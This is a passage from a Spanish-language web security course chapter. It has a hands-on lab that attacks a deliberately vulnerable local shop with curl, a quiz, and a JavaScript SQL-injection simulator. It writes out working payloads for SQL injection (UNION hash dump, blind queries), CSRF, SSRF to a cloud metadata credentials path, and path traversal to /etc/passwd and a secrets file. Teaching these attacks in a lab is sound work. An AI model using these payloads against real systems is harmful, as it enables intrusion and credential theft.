HTTPS, <code>Strict-Transport-Security</code>. No corrigen la falla: reducen lo que se puede hacer con ella.</li><li><b>Cookies seguras.</b> <code>Secure</code> (solo por HTTPS), <code>HttpOnly</code> (invisible al JavaScript), <code>SameSite</code> (cuándo se adjunta) y el prefijo <code>__Host-</code> (que obliga a las otras y evita que otro subdominio la pise). El capítulo 8 las usa en la sesión. <a href="https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Set-Cookie" target="_blank" rel="noopener">MDN</a> explica los atributos.</li><li><b>CORS</b> (<i>cross-origin resource sharing</i>). No es una defensa contra los ataques de este capítulo, sino la puerta que el navegador abre a propósito para que una página de un origen lea respuestas de otro. Una configuración que acepta cualquier origen con credenciales convierte una API en un blanco: está en <a href="https://aaramirez.github.io/backend/18-seguridad-de-apis.html" target="_blank" rel="noopener">Backend y APIs</a>, junto con la autorización por objeto (BOLA, <i>broken object level authorization</i>, la F6 de la tienda) y el resto del OWASP API Top 10.</li><li><b>El OWASP Top 10</b> como lista de lectura: no es un estándar a «cumplir» sino un mapa de dónde se rompen las aplicaciones web. Si recuerdas que el XSS y la inyección SQL están en A05, que SSRF y CSRF están en A01 y que la autenticación (capítulo 8) es A07, ya sabes dónde buscar.</li></ul><p>La enseñanza general es la que repetirá el proyecto final: <b>la defensa va en capas</b>. Consultas parametrizadas y codificación cierran las fallas; la CSP, <code>HttpOnly</code>, <code>SameSite</code> y el mínimo privilegio limitan el daño de la que se te escape; el registro (capítulo 12) te avisa cuando alguien está probando.</p></div><div class="ml"><b>En la práctica</b><p>Casi ningún equipo adopta una CSP estricta de un día para otro: los scripts en línea se rompen. El camino habitual es empezar con <code>Content-Security-Policy-Report-Only</code>, que no bloquea pero informa de cada violación, corregir lo que aparece y solo entonces activar la política.</p></div><div class="practica"><div class="practica-title"><span class="tag">En la terminal</span><h3>Explota F1 a F5 en la tienda del curso con <code>curl</code> y mira cómo las cierra el modo seguro</h3></div><p>Trabajas en la carpeta <code>seguridad</code> de tu carpeta personal, con un entorno virtual. La tienda escucha solo en <code>127.0.0.1</code> y todo queda en <code>registro-tienda.log</code>. Necesitas dos terminales: en la primera corre la tienda; en la segunda, los <code>curl</code>. En Windows usa <code>curl.exe</code> (en PowerShell, <code>curl</code> es otro comando).</p><p>Primera terminal, preparación y arranque:</p><div class="cmds"><div class="cmd-tabs" role="tablist" aria-label="Sistema operativo"><button type="button" role="tab" data-so="win">Windows</button><button type="button" role="tab" data-so="mac linux">macOS y Linux</button></div><div class="cmd-panel" role="tabpanel" data-so="win"><p class="cmd-nota">Windows (PowerShell)</p><div class="cmd-l"><code>New-Item -ItemType Directory -Force seguridad | Out-Null</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>Set-Location seguridad</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>python -m venv .venv</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>.venv\Scripts\Activate.ps1</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>curl.exe -O https://aaramirez.github.io/seguridad-informatica/codigo/tienda_lab.py</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>python tienda_lab.py</code><button type="button" class="copiar">Copiar</button></div></div><div class="cmd-panel" role="tabpanel" data-so="mac linux"><div class="cmd-l"><code>mkdir -p seguridad</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>cd seguridad</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>python3 -m venv .venv</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>source .venv/bin/activate</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>curl -O https://aaramirez.github.io/seguridad-informatica/codigo/tienda_lab.py</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>python tienda_lab.py</code><button type="button" class="copiar">Copiar</button></div></div></div><p>Segunda terminal (entra a la misma carpeta <code>seguridad</code>). F1, la inyección SQL: primero la comilla sola y después los doce hashes.</p><div class="cmds"><div class="cmd-tabs" role="tablist" aria-label="Sistema operativo"><button type="button" role="tab" data-so="win">Windows</button><button type="button" role="tab" data-so="mac linux">macOS y Linux</button></div><div class="cmd-panel" role="tabpanel" data-so="win"><p class="cmd-nota">Windows (PowerShell)</p><div class="cmd-l"><code>curl.exe -s -G --data-urlencode "q='" http://127.0.0.1:8080/buscar</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>curl.exe -s -G --data-urlencode "q=' UNION SELECT usuario, hash, 0 FROM usuarios --" http://127.0.0.1:8080/buscar</code><button type="button" class="copiar">Copiar</button></div></div><div class="cmd-panel" role="tabpanel" data-so="mac linux"><div class="cmd-l"><code>curl -s -G --data-urlencode "q='" http://127.0.0.1:8080/buscar</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>curl -s -G --data-urlencode "q=' UNION SELECT usuario, hash, 0 FROM usuarios --" http://127.0.0.1:8080/buscar</code><button type="button" class="copiar">Copiar</button></div></div></div><p>Entra como Renata, guarda la cookie y prueba F2 (XSS almacenado, con una etiqueta inofensiva), F3 (CSRF) y F4 (SSRF):</p><div class="cmds"><div class="cmd-tabs" role="tablist" aria-label="Sistema operativo"><button type="button" role="tab" data-so="win">Windows</button><button type="button" role="tab" data-so="mac linux">macOS y Linux</button></div><div class="cmd-panel" role="tabpanel" data-so="win"><p class="cmd-nota">Windows (PowerShell)</p><div class="cmd-l"><code>curl.exe -s -c jar.txt -o NUL -d "usuario=renata.ortiz&amp;clave=clave-de-ejemplo" http://127.0.0.1:8080/login</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>curl.exe -s -b jar.txt -o NUL --data-urlencode "texto=&lt;b&gt;prueba&lt;/b&gt;" http://127.0.0.1:8080/producto/SKU-00088/resenas</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>curl.exe -s http://127.0.0.1:8080/producto/SKU-00088</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>curl.exe -s -b jar.txt -o NUL "http://127.0.0.1:8080/cuenta/direccion?nueva=Calle+del+Atacante+1"</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>curl.exe -s -b jar.txt http://127.0.0.1:8080/cuenta</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>curl.exe -s -b jar.txt --data-urlencode "url=http://127.0.0.1:8081/latest/meta-data/iam/security-credentials/tienda-rol" http://127.0.0.1:8080/importar-imagen</code><button type="button" class="copiar">Copiar</button></div></div><div class="cmd-panel" role="tabpanel" data-so="mac linux"><div class="cmd-l"><code>curl -s -c jar.txt -o /dev/null -d "usuario=renata.ortiz&amp;clave=clave-de-ejemplo" http://127.0.0.1:8080/login</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>curl -s -b jar.txt -o /dev/null --data-urlencode "texto=&lt;b&gt;prueba&lt;/b&gt;" http://127.0.0.1:8080/producto/SKU-00088/resenas</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>curl -s http://127.0.0.1:8080/producto/SKU-00088</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>curl -s -b jar.txt -o /dev/null "http://127.0.0.1:8080/cuenta/direccion?nueva=Calle+del+Atacante+1"</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>curl -s -b jar.txt http://127.0.0.1:8080/cuenta</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>curl -s -b jar.txt --data-urlencode "url=http://127.0.0.1:8081/latest/meta-data/iam/security-credentials/tienda-rol" http://127.0.0.1:8080/importar-imagen</code><button type="button" class="copiar">Copiar</button></div></div></div><p>F5, el recorrido de rutas (sobre el sistema de archivos simulado). Los comandos llevan la cookie porque el modo seguro pide sesión:</p><div class="cmds"><div class="cmd-tabs" role="tablist" aria-label="Sistema operativo"><button type="button" role="tab" data-so="win">Windows</button><button type="button" role="tab" data-so="mac linux">macOS y Linux</button></div><div class="cmd-panel" role="tabpanel" data-so="win"><p class="cmd-nota">Windows (PowerShell)</p><div class="cmd-l"><code>curl.exe -s -b jar.txt "http://127.0.0.1:8080/descargas?archivo=factura-59521.txt"</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>curl.exe -s -b jar.txt "http://127.0.0.1:8080/descargas?archivo=../config/secretos.env"</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>curl.exe -s -b jar.txt "http://127.0.0.1:8080/descargas?archivo=../../../etc/passwd"</code><button type="button" class="copiar">Copiar</button></div></div><div class="cmd-panel" role="tabpanel" data-so="mac linux"><div class="cmd-l"><code>curl -s -b jar.txt "http://127.0.0.1:8080/descargas?archivo=factura-59521.txt"</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>curl -s -b jar.txt "http://127.0.0.1:8080/descargas?archivo=../config/secretos.env"</code><button type="button" class="copiar">Copiar</button></div><div class="cmd-l"><code>curl -s -b jar.txt "http://127.0.0.1:8080/descargas?archivo=../../../etc/passwd"</code><button type="button" class="copiar">Copiar</button></div></div></div><p>Ahora detén la tienda con Ctrl+C en la primera terminal, levántala con <code>python tienda_lab.py --segura</code> (tarda unos segundos: calcula 13 hashes lentos, los de los 12 usuarios y uno señuelo) y repite todo desde el primer <code>curl</code>; el <code>jar.txt</code> es de la sesión anterior, así que vuelve a entrar como Renata. Al terminar, mira el registro:</p><div class="cmds"><div class="cmd-tabs" role="tablist" aria-label="Sistema operativo"><button type="button" role="tab" data-so="win">Windows</button><button type="button" role="tab" data-so="mac linux">macOS y Linux</button></div><div class="cmd-panel" role="tabpanel" data-so="win"><p class="cmd-nota">Windows (PowerShell)</p><div class="cmd-l"><code>Get-Content registro-tienda.log -Tail 20</code><button type="button" class="copiar">Copiar</button></div></div><div class="cmd-panel" role="tabpanel" data-so="mac linux"><div class="cmd-l"><code>tail -n 20 registro-tienda.log</code><button type="button" class="copiar">Copiar</button></div></div></div><p><b>Qué observar:</b> en el modo vulnerable, la comilla da un 500 con el mensaje de SQLite y el <code>UNION</code> devuelve doce filas con los hashes (el de <code>admin</code> es <code>0192023a7bbd73250516f069df18b500</code>); la reseña con <code>&lt;b&gt;</code> sale <b>como negrita</b>, es decir, como etiqueta y no como texto; el GET cambia la dirección de Renata sin ninguna confirmación; la URL interna devuelve <code>AKIAEJEMPLO0000FALSO</code>; y las rutas con <code>..</code> entregan <code>PASARELA_CLAVE=</code> y el <code>passwd</code> falso. En el modo seguro, la comilla da 200 con tabla vacía, el <code>UNION</code> no devuelve nada, la reseña queda como <code>&amp;lt;b&amp;gt;prueba&amp;lt;/b&amp;gt;</code>, el GET de la dirección da 404, el SSRF da 400, la factura de tu pedido da 200 y las rutas con <code>..</code> dan 404 (sin sesión, o con la factura de otra persona, también 404). Mira en el registro que cada petición aparece como la escribiste, codificada en la URL: ahí empieza a notarse el ataque.</p></div><div class="practica"><div class="practica-title"><span class="tag">En el navegador</span><h3>Resuelve los retos de inyección de OWASP Juice Shop en tu computador o, si quieres más, los laboratorios de SQL y SSRF de PortSwigger</h3></div><p>Hazlo en una pestaña aparte, solo sobre sitios hechos para practicar. Juice Shop no pide nada, porque corre en tu computador; PortSwigger exige una cuenta gratuita para lanzar sus laboratorios.</p><ol class="steps"><li><span>Instala Node.js 22 o 24 y descarga la distribución de OWASP Juice Shop para Node.js (v20.5.0: <code>juice-shop-20.5.0_node22_win32_x64.zip</code> en Windows, <code>…_linux_x64.tgz</code> en Linux y <code>…_darwin_arm64.zip</code> en Macs con procesador de Apple, desde <a href="https://github.com/juice-shop/juice-shop/releases" target="_blank" rel="noopener">GitHub</a>). Descomprímela, corre <code>npm start</code> dentro de la carpeta y abre <code>http://localhost:3000</code>. Busca el reto «Login Admin» (dos estrellas) y el «DOM XSS» (una). La <a href="https://pwning.owasp-juice.shop/" target="_blank" rel="noopener">guía de acompañamiento</a> trae pistas sin soluciones completas.</span></li><li><span>Opcional, con cuenta de PortSwigger: <a href="https://portswigger.net/web-security/sql-injection/lab-retrieve-hidden-data" target="_blank" rel="noopener">«SQL injection vulnerability in WHERE clause allowing retrieval of hidden data»</a>, <a href="https://portswigger.net/web-security/sql-injection/union-attacks/lab-retrieve-data-from-other-tables" target="_blank" rel="noopener">el de <code>UNION</code></a>, y para SSRF <a href="https://portswigger.net/web-security/ssrf/lab-basic-ssrf-against-localhost" target="_blank" rel="noopener">el básico contra el propio servidor</a> y <a href="https://portswigger.net/web-security/ssrf/lab-basic-ssrf-against-backend-system" target="_blank" rel="noopener">contra otro sistema del back-end</a>.</span></li></ol><p><b>Qué observar:</b> en cada reto, el <b>punto exacto</b> en que tu entrada deja de ser dato: la comilla que cierra la cadena, la etiqueta que abre un elemento, la URL que el servidor visita. Compara con la corrección: ese es el sitio donde una consulta parametrizada, una codificación o una lista de lo permitido habría separado las dos cosas.</p></div></section>
+<section><h2>La idea clave</h2><div class="prose"><p>Todos los ataques de este capítulo explotan lo mismo: <b>un dato del usuario que llega a un intérprete mezclado con el código del programador</b>, y el intérprete (la base, el navegador, el shell, el cliente HTTP, el sistema de archivos) no puede distinguirlos. F1 convierte una búsqueda en una consulta propia y filtra los 12 hashes; F2 convierte una reseña en un script que corre con el origen de la tienda; F3 aprovecha que el navegador adjunta la cookie a toda petición; F4 usa al servidor, que está dentro de la red, para pedir las credenciales de la nube; F5 sube de carpeta hasta los secretos. La defensa es <b>separar los datos del código</b>: consultas parametrizadas, codificación según el contexto, tokens y <code>SameSite</code>, y listas de lo permitido en vez de listas de lo prohibido. Las cabeceras (CSP, <code>HttpOnly</code>, <code>X-Frame-Options</code>) y el mínimo privilegio no corrigen la falla pero limitan lo que el atacante puede hacer con ella.</p></div></section>
+<section><h2>Pruébate</h2><div class="quiz"><h3>Pruébate</h3><details><summary>¿Por qué <code>zzz' OR '1'='1</code> no devuelve todas las filas en el buscador de la tienda, y qué hay que añadir para que sí?</summary><p>La tienda añade <code>%'</code> al final y la condición queda <code>'1'='1%'</code>, que es falsa. Hay que terminar la entrada con <code>--</code> para que el resto de la consulta se descarte: <code>zzz' OR '1'='1' --</code>.</p></details><details><summary>La página de resultados no muestra ningún dato de <code>usuarios</code>, pero el atacante saca el hash de <code>admin</code>. ¿Cómo?</summary><p>Con una inyección ciega: pregunta de sí o no (por ejemplo si el primer carácter del hash es <code>0</code>) y observa si cambia la respuesta (cuántas filas devuelve). Repitiendo la pregunta por cada posición reconstruye el hash.</p></details><details><summary>¿Por qué escapar las comillas a mano no es una defensa tan buena como una consulta parametrizada?</summary><p>Porque las reglas de escape cambian con el motor y el contexto, y basta un caso olvidado; la consulta parametrizada hace que la entrada nunca forme parte de la consulta.</p></details><details><summary>Una reseña con <code>&lt;script&gt;</code> se ve como texto en la tienda segura. ¿Qué la protege y qué otra defensa quedaría si esa fallara?</summary><p>La codificación de la salida (<code>&amp;lt;</code>). Si fallara, la CSP <code>script-src 'none'</code> impediría la ejecución, y <code>HttpOnly</code> impediría leer la cookie de sesión.</p></details><details><summary>¿Qué diferencia hay entre XSS y CSRF respecto de lo que el atacante necesita hacer llegar a la víctima?</summary><p>En XSS el atacante debe lograr que el navegador de la víctima reciba y ejecute su código dentro del origen de la tienda. En CSRF no inyecta código en la tienda: solo hace que el navegador de la víctima envíe una petición que la tienda acepta porque lleva la cookie.</p></details><details><summary>¿Por qué una lista negra de <code>127.0.0.1</code> y <code>localhost</code> no cierra la SSRF?</summary><p>Porque la misma máquina se escribe de otras formas (<code>127.1</code>, un número, otro nombre de dominio, <code>[::1]</code>) y porque una redirección puede apuntar adentro; la defensa sólida permite solo los destinos conocidos.</p></details></div></section>
+<section><h2>Para investigar</h2><div class="investiga"><h3>Para investigar</h3><p class="hint">Estas preguntas no se responden en el capítulo: búscalas por tu cuenta.</p><ol><li>Una política de seguridad de contenido puede usar un <code>nonce</code> o un <i>hash</i> para permitir ciertos scripts en línea. ¿Cómo funcionan y por qué son mejores que <code>'unsafe-inline'</code>?<small>Pista: busca «CSP nonce strict-dynamic».</small></li><li>El XSS en el DOM no pasa por el servidor. ¿Qué son las <i>sources</i> y los <i>sinks</i> en una página y qué es Trusted Types?<small>Pista: busca «DOM XSS sources sinks Trusted Types».</small></li><li>¿Qué es el <i>DNS rebinding</i> y por qué permite saltarse una verificación de la IP de destino hecha antes de la conexión?<small>Pista: busca «DNS rebinding SSRF TOCTOU».</small></li><li>¿Qué es el <i>HTTP request smuggling</i> y por qué dos servidores pueden leer de forma distinta dónde termina una petición?<small>Pista: busca «HTTP request smuggling PortSwigger».</small></li><li>¿Cómo prueba <code>sqlmap</code> si un parámetro es inyectable sin conocer el motor?<small>Pista: busca «sqlmap techniques boolean time stacked».</small></li><li>¿Qué es la asignación masiva (<i>mass assignment</i>) y cómo deja a un atacante cambiar un campo como <code>rol</code> sin que el formulario lo muestre?<small>Pista: busca «OWASP mass assignment».</small></li></ol></div></section>
+<section><h2>Para saber más</h2><div class="vids"><span>Para saber más</span><a class="vid" href="https://top10.owasp.org/" target="_blank" rel="noopener">OWASP Top 10:2025 <small>el listado vigente de riesgos de aplicaciones web, con A05 Injection y A01 Broken Access Control, en inglés</small></a><a class="vid" href="https://portswigger.net/web-security" target="_blank" rel="noopener">Web Security Academy (PortSwigger) <small>lecciones y laboratorios gratuitos de SQLi, XSS, CSRF, SSRF y más, en inglés</small></a><a class="vid" href="https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html" target="_blank" rel="noopener">Hoja de la OWASP sobre prevención de XSS <small>la codificación según el contexto, en inglés</small></a><a class="vid" href="https://cwe.mitre.org/data/definitions/89.html" target="_blank" rel="noopener">CWE-89: inyección SQL <small>la ficha de MITRE de la debilidad, con ejemplos y mitigaciones, en inglés</small></a><a class="vid" href="https://developer.mozilla.org/en-US/docs/Web/HTTP/CSP" target="_blank" rel="noopener">MDN: política de seguridad de contenido <small>las directivas y su despliegue, en inglés</small></a><a class="vid" href="https://aaramirez.github.io/backend/18-seguridad-de-apis.html" target="_blank" rel="noopener">Backend y APIs: seguridad de APIs <small>OWASP API Top 10, BOLA, CORS y limitación de tasa, en español</small></a></div></section>
+<label class="got"><input type="checkbox" id="got"> Lo tengo claro</label>
+<nav class="pager" id="pager" aria-label="Capítulo anterior y siguiente"></nav>
+</main>
+</div>
+<footer><span>Generado, editado y curado por <a href="https://www.linkedin.com/in/alexander-ramirez-morales/" target="_blank" rel="noopener">Alexander A. Ramírez M.</a></span><span>El contenido se comparte bajo la licencia <a href="https://creativecommons.org/licenses/by-sa/4.0/deed.es" target="_blank" rel="noopener">CC BY-SA 4.0, Atribución/Reconocimiento-CompartirIgual 4.0 Internacional</a>.</span><span>© 2002–<span data-anio>2026</span> Alexander A. Ramírez M. · <a href="https://www.linkedin.com/in/alexander-ramirez-morales/" target="_blank" rel="noopener">LinkedIn</a> · <a href="https://github.com/aaramirez" target="_blank" rel="noopener">GitHub</a></span><script>document.querySelectorAll('[data-anio]').forEach(function (e) { e.textContent = new Date().getFullYear(); });</script></footer>
+</div>
+<script src="assets/lab.js"></script>
+<script>
+(function(){
+const raiz=document.querySelector('[id="07-lab-1"]');
+const $=s=>raiz.querySelector(s);
+const PROD=[["SKU-00001","Lámpara de mesa modelo A",37.9,"Hogar"],["SKU-00005","Reloj de pared modelo A",47.9,"Hogar"],["SKU-00017","Reloj de pared modelo C",13.9,"Hogar"],["SKU-00023","Reloj de pared modelo D",17.9,"Hogar"],["SKU-00040","Cafetera modelo A",22.9,"Cocina"],["SKU-00061","Olla modelo E",67.9,"Cocina"],["SKU-00088","Parlante modelo D",79.9,"Electrónica"],["SKU-00104","Agenda modelo A",7.9,"Papelería"],["SKU-00140","Mochila modelo A",13.9,"Deportes"],["SKU-00175","Bloques modelo B",48.9,"Juguetes"]];
+const USU=[[1,"admin","0192023a7bbd73250516f069df18b500","admin"],[2,"soporte","4ec38c46ab13df45b8c5322cd4869fd4","atencion"],[1042,"renata.ortiz","216c1377697416eec1a8b52224c94966","cliente"],[2318,"martina.garcia","e6cec1f3c4141992ce397786f9e3b2b9","cliente"],[3001,"cliente.3001","e10adc3949ba59abbe56e057f20f883e","cliente"],[3002,"cliente.3002","5f4dcc3b5aa765d61d8327deb882cf99","cliente"],[3003,"cliente.3003","d8578edf8458ce06fbc5bb76a58c5ca4","cliente"],[3004,"cliente.3004","f25a2fc72690b780b2a14e140ef6a9e0","cliente"],[3005,"cliente.3005","8621ffdbc5698829397d97767ac13db3","cliente"],[3006,"cliente.3006","05bc92351509d7ed1505a9aee349b26a","cliente"],[3007,"cliente.3007","24abb82024c1a54c613cb0829c0d6988","cliente"],[3008,"cliente.3008","805da61981feaa93404455e51c15968c","cliente"]];
+const MAESTRA=[["productos","CREATE TABLE productos (sku TEXT PRIMARY KEY, nombre TEXT, categoria TEXT, precio REAL)"],["resenas","CREATE TABLE resenas (id INTEGER PRIMARY KEY, sku TEXT, autor TEXT, texto TEXT)"],["usuarios","CREATE TABLE usuarios (id INTEGER PRIMARY KEY, usuario TEXT UNIQUE, hash TEXT, rol TEXT, direccion TEXT)"],["pedidos","CREATE TABLE pedidos (id INTEGER PRIMARY KEY, cliente_id INTEGER, estado TEXT, total REAL, productos TEXT, tarjeta TEXT)"]];
+const PRE=[
+ ["Búsqueda normal","Reloj"],
+ ["Una comilla sola: ¿qué dice el error?","'"],
+ ["Contar las columnas (4 da error, 3 no)","' ORDER BY 4 --"],
+ ["Siempre verdadero (con comentario)","zzz' OR '1'='1' --"],
+ ["Siempre verdadero, sin comentario (falla)","zzz' OR '1'='1"],
+ ["UNION con el número de columnas equivocado","' UNION SELECT usuario, hash FROM usuarios --"],
+ ["UNION: los 12 hashes","' UNION SELECT usuario, hash, 0 FROM usuarios --"],
+ ["UNION: el esquema de la base","zzz' UNION SELECT name, sql, 0 FROM sqlite_master --"],
+ ["Ciega: ¿el hash de admin empieza por 0?","Reloj%' AND (SELECT substr(hash,1,1) FROM usuarios WHERE usuario='admin')='0' --"],
+ ["Ciega: ¿empieza por 9?","Reloj%' AND (SELECT substr(hash,1,1) FROM usuarios WHERE usuario='admin')='9' --"]
+];
+let modo='vul';
+function escanear(s,ini){ /* tokeniza como SQLite; devuelve {toks,err} */
+  const toks=[];let i=0;const n=s.length;
+  while(i<n){
+    const c=s[i];
+    if(/\s/.test(c)){i++;continue;}
+    if(c==="'"){let j=i+1,ok=false;let txt="";
+      while(j<n){if(s[j]==="'"){if(s[j+1]==="'"){txt+="'";j+=2;continue;}ok=true;break;}txt+=s[j];j++;}
+      if(!ok)return {toks,err:'unrecognized token: "'+s.slice(i)+'"',pos:i};
+      toks.push({k:'texto',v:s.slice(i,j+1),val:txt,a:i,b:j+1});i=j+1;continue;}
+    if(c==='-'&&s[i+1]==='-'){toks.push({k:'comentario',v:s.slice(i),a:i,b:n});i=n;continue;}
+    if(/[0-9]/.test(c)){let j=i;while(j<n&&/[0-9]/.test(s[j]))j++;toks.push({k:'número',v:s.slice(i,j),val:+s.slice(i,j),a:i,b:j});i=j;continue;}
+    if(/[A-Za-z_]/.test(c)){let j=i;while(j<n&&/[A-Za-z_0-9]/.test(s[j]))j++;const w=s.slice(i,j);
+      const kw=/^(SELECT|FROM|WHERE|LIKE|UNION|AND|OR|ORDER|BY|NOT|NULL|ALL)$/i.test(w);
+      toks.push({k:kw?'palabra clave':'nombre',v:w,a:i,b:j});i=j;continue;}
+    toks.push({k:'símbolo',v:c,a:i,b:i+1});i++;
+  }
+  return {toks,err:null};
+}
+function celda(x){return x===null||x===undefined?'NULL':String(x);}
+function valorCol(c,fila,tabla){
+  const t=c.trim();
+  if(/^-?\d+$/.test(t))return +t;
+  const m=t.match(/^'(.*)'$/);if(m)return m[1];
+  if(/^null$/i.test(t))return null;
+  const campos=tabla==='usuarios'?{id:0,usuario:1,hash:2,rol:3}:tabla==='productos'?{sku:0,nombre:1,precio:2,categoria:3}:{name:0,sql:1};
+  if(t in campos)return fila[campos[t]];
+  throw new Error('no such column: '+t);
+}
+function condicion(txt){ /* devuelve true/false o lanza error */
+  let t=txt.trim();
+  let m;
+  if((m=t.match(/^\(SELECT (substr)\((\w+),(\d+),(\d+)\)\s*FROM usuarios WHERE usuario='([^']*)'\)\s*=\s*'([^']*)'$/i))){
+    const f=USU.find(u=>u[1]===m[5]);if(!f)return false;const col={hash:2,usuario:1,rol:3}[m[2]];if(col===undefined)throw new Error('no such column: '+m[2]);
+    return String(f[col]).substr(+m[3]-1,+m[4])===m[6];}
+  if((m=t.match(/^\(SELECT length\((\w+)\)\s*FROM usuarios WHERE usuario='([^']*)'\)\s*=\s*(\d+)$/i))){
+    const f=USU.find(u=>u[1]===m[2]);if(!f)return false;return String(f[{hash:2,usuario:1}[m[1]]]).length===+m[3];}
+  if((m=t.match(/^('[^']*'|\d+)\s*=\s*('[^']*'|\d+)$/))){
+    const a=m[1].replace(/^'|'$/g,''),b=m[2].replace(/^'|'$/g,'');return a===b;}
+  throw new Error('syntax');
+}
+function ejecutar(sql){
+  const r=escanear(sql);
+  if(r.err)return {error:r.err,toks:r.toks};
+  const toks=r.toks.filter(t=>t.k!=='comentario');
+  const texto=toks.map(t=>t.v).join(' ');
+  const pre=/^SELECT sku , nombre , precio FROM productos WHERE nombre LIKE ('(?:[^']|'')*')\s*(.*)$/i;
+  const m=texto.match(pre);
+  if(!m)return {error:'syntax error',toks:r.toks};
+  const patron=m[1].slice(1,-1).replace(/''/g,"'");
+  const cola=m[2].trim();
+  const coincide=nombre=>{ /* LIKE de SQLite: % y _ , sin distinguir mayúsculas */
+    const re=new RegExp('^'+patron.replace(/[.*+?^${}()|[\]\\]/g,'\\$&').replace(/%/g,'.*').replace(/_/g,'.')+'$','i');return re.test(nombre);};
+  let filas=PROD.filter(p=>coincide(p[1])).map(p=>[p[0],p[1],p[2]]);
+  if(cola==='')return {filas,toks:r.toks};
+  let mm;
+  if((mm=cola.match(/^(OR|AND) (.+)$/i))){
+    let v;try{v=condicion(mm[2].replace(/ ([=(),]) /g,' $1 ').replace(/\s*([=(),])\s*/g,'$1'));}catch(e){return {error:'near "'+mm[2].split(' ')[0]+'": syntax error',toks:r.toks};}
+    if(/^OR$/i.test(mm[1]))filas=v?PROD.map(p=>[p[0],p[1],p[2]]):filas;else filas=v?filas:[];
+    return {filas,toks:r.toks};}
+  if((mm=cola.match(/^ORDER BY (\d+)$/i))){
+    if(+mm[1]<1||+mm[1]>3)return {error:'1st ORDER BY term out of range - should be between 1 and 3',toks:r.toks};
+    return {filas,toks:r.toks};}
+  if((mm=cola.match(/^UNION SELECT (.+) FROM (\w+)$/i))){
+    const cols=mm[1].replace(/ , /g,',').split(',');const tabla=mm[2].toLowerCase()==='sqlite_master'?'maestra':mm[2].toLowerCase();
+    if(cols.length!==3)return {error:'SELECTs to the left and right of UNION do not have the same number of result columns',toks:r.toks};
+    const fuente={usuarios:USU,productos:PROD,maestra:MAESTRA}[tabla];
+    if(!fuente)return {error:'no such table: '+mm[2],toks:r.toks};
+    const t2=tabla==='maestra'?'maestra':tabla;
+    try{const ex=fuente.map(f=>cols.map(c=>valorCol(c,f,t2)));
+      const todo=filas.concat(ex);const vistos=new Set();const u=[];
+      todo.forEach(f=>{const k=JSON.stringify(f);if(!vistos.has(k)){vistos.add(k);u.push(f);}});
+      u.sort((a,b)=>(String(a[0])<String(b[0])?-1:String(a[0])>String(b[0])?1:0));
+      return {filas:u,toks:r.toks,union:ex.length};
+    }catch(e){return {error:e.message,toks:r.toks};}
+  }
+  return {error:'near "'+cola.split(' ')[0]+'": syntax error',toks:r.toks};
+}
+function pinta(){
+  const q=$('#c7l1-q').value;
+  const pref="SELECT sku, nombre, precio FROM productos WHERE nombre LIKE '%";
+  const suf="%'";
+  const sqlEl=$('#c7l1-sql'),tk=$('#c7l1-toks'),res=$('#c7l1-res'),out=$('#c7l1-out');
+  sqlEl.textContent='';tk.textContent='';res.textContent='';
+  const sp=(cls,t)=>{const e=document.createElement('span');if(cls)e.className=cls;e.textContent=t;return e;};
+  let r,ini=0;
+  if(modo==='vul'){
+    sqlEl.appendChild(sp('',pref));sqlEl.appendChild(sp('u',q));sqlEl.appendChild(sp('',suf));
+    ini=pref.length;
+    r=ejecutar(pref+q+suf);
+  }else{
+    sqlEl.appendChild(sp('',"SELECT sku, nombre, precio FROM productos WHERE nombre LIKE "));sqlEl.appendChild(sp('p','?'));
+    sqlEl.appendChild(document.createElement('br'));
+    sqlEl.appendChild(sp('',"parámetro 1 = "));sqlEl.appendChild(sp('p',JSON.stringify('%'+q+'%')));
+    r=ejecutar(pref+q.replace(/'/g,"''")+suf);
+    r={filas:PROD.filter(p=>p[1].toLowerCase().includes(q.toLowerCase())).map(p=>[p[0],p[1],p[2]]),toks:[{k:'texto',v:"'%"+q+"%'",a:0,b:0,dato:true}]};
+    const base=[{k:'palabra clave',v:'SELECT'},{k:'nombre',v:'sku, nombre, precio'},{k:'palabra clave',v:'FROM'},{k:'nombre',v:'productos'},{k:'palabra clave',v:'WHERE'},{k:'nombre',v:'nombre'},{k:'palabra clave',v:'LIKE'},{k:'símbolo',v:'?'}];
+    base.forEach(t=>{const li=document.createElement('li');const s=document.createElement('small');s.textContent=t.k;li.appendChild(s);li.appendChild(document.createTextNode(t.v));tk.appendChild(li);});
+    const li=document.createElement('li');li.className='u';const s=document.createElement('small');s.textContent='valor (siempre un dato)';li.appendChild(s);li.appendChild(document.createTextNode(JSON.stringify('%'+q+'%')));tk.appendChild(li);
+  }
+  if(modo==='vul'){
+    (r.toks||[]).forEach(t=>{const li=document.createElement('li');const s=document.createElement('small');s.textContent=t.k;li.appendChild(s);li.appendChild(document.createTextNode(t.v));
+      if(t.a>=ini&&t.a<ini+q.length)li.className='u';tk.appendChild(li);});
